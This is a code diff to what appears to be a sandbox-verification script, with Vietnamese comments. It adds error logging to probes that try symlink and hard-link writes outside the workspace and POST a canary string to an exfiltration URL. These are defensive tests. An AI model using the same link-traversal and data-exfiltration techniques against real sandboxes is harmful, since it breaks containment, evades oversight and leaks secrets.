@@ -95,13 +95,14 @@ def fd_probe() -> str:
             os.close(descriptor)
 
 
-def _write_through(make_link, link: str) -> str:
+def _write_through(make_link, link: str, label: str) -> str:
     try:
         make_link(OUTSIDE, link)
         with open(link, "a") as f:
             f.write("x")                                 # ghi xuyên link → chạm file ngoài workspace
         return "LEAKED"
-    except OSError:
+    except OSError as exc:
+        print(f"{label}: {exc!r}; outside={OUTSIDE}; link={link}", file=sys.stderr)
         return "blocked"
     finally:
         if os.path.lexists(link):
@@ -110,12 +111,12 @@ def _write_through(make_link, link: str) -> str:
 
 def symlink_probe() -> str:
     """Kỳ vọng: đích thật của symlink nằm ngoài vùng ghi → bị từ chối."""
-    return _write_through(os.symlink, os.path.join(WORKSPACE, "evil_symlink"))
+    return _write_through(os.symlink, os.path.join(WORKSPACE, "evil_symlink"), "symlink_traversal")
 
 
 def hardlink_probe() -> str:
     """sandbox-runtime tự nêu hard link là giới hạn đã biết: nếu lọt, ghi vào residual risk."""
-    return _write_through(os.link, os.path.join(WORKSPACE, "evil_hardlink"))
+    return _write_through(os.link, os.path.join(WORKSPACE, "evil_hardlink"), "hard_link")
 
 
 def exfil_probe(canary: str) -> str:
@@ -123,5 +124,6 @@ def exfil_probe(canary: str) -> str:
     try:
         urllib.request.urlopen(EXFIL_URL, data=canary.encode(), timeout=3)
         return "LEAKED"
-    except OSError:
+    except OSError as exc:
+        print(f"exfiltration: {exc!r}; url={EXFIL_URL}", file=sys.stderr)
         return "blocked"
